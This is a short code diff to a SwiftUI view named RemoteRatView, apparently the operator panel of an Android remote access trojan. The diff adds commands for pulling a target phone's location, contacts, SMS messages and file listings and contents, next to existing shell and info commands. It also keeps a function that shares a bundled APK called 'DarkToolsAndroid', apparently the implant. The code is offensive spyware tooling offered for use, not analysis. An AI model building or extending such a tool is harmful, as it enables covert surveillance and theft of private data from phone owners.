@@ -85,10 +85,15 @@ struct RemoteRatView: View {
                     Picker("", selection: $command) {
                         Text("shell").tag("shell")
                         Text("info").tag("info")
+                        Text("location").tag("location")
+                        Text("contacts").tag("contacts")
+                        Text("sms").tag("sms")
+                        Text("files_list").tag("files_list")
+                        Text("files_read").tag("files_read")
                     }
                     .pickerStyle(.menu)
                     
-                    TextField("Komut / Argüman", text: $args)
+                    TextField("Komut / Argüman (Örn: /sdcard/)", text: $args)
                         .textFieldStyle(.roundedBorder)
                         .autocorrectionDisabled()
                         .textInputAutocapitalization(.never)
@@ -118,7 +123,6 @@ struct RemoteRatView: View {
     }
     
     private func shareAPK() {
-        // Uygulama icindeki Resources klasorunden APK'yi bul
         if let url = Bundle.main.url(forResource: "DarkToolsAndroid", withExtension: "apk") {
             apkURL = url
             showShareSheet = true
